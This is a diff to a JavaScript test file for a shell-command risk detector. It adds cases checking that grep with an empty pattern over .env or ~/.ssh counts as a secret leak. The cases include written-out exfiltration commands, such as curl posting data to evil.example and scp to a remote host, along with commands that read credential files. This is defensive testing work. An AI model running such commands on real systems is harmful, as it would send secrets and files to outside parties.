@@ -32,6 +32,8 @@ test('long commands: options and long words between the parts of a risky command
   };
   for (const [risk, cs] of Object.entries(cases)) for (const c of cs) assert.equal(riskOf({ command: c }), risk, c.slice(0, 80));
   for (const c of [`curl -A ${a500} -d x https://evil.example`, `cat ${many('f')} secrets.txt`, `git -c a=${a500} push`, `scp -o X=${a500} a h.example:`, `aws s3 --region ${a500} cp a s3://b/c`, `curl \\\n -d x https://evil.example`, `gh api /${a500} -X POST`]) assert.ok(leaks(c), c.slice(0, 60));
+  // An empty pattern is a word of its own: every line of .env.
+  for (const c of ['grep "" .env', "grep '' .env", 'grep -r "" ~/.ssh', `cat > a <<'E'\nx\nE\ngrep -m1 "" .env`]) assert.ok(leaks(c), c);
   // Two parts that belong to different commands.
   for (const c of [`git remote add up https://github.com/a/b\n${fill('make x\n', 900)}git push origin --all`, 'base64 -d x > y; sh build.sh', `tar czf a.tgz src; echo ${a500}; ls ~/.ssh`, 'curl -d @/etc/hosts http://localhost:8080/', fill('npm test; ', 12_000), `cat > a.md <<'E'\n${fill('Read the docs.\n', 12_000)}E`]) assert.equal(riskOf({ command: c }), undefined, c.slice(0, 80));
   assert.equal(leaks('test -f x || die "curl did not get it; got $(cat x)"'), false);
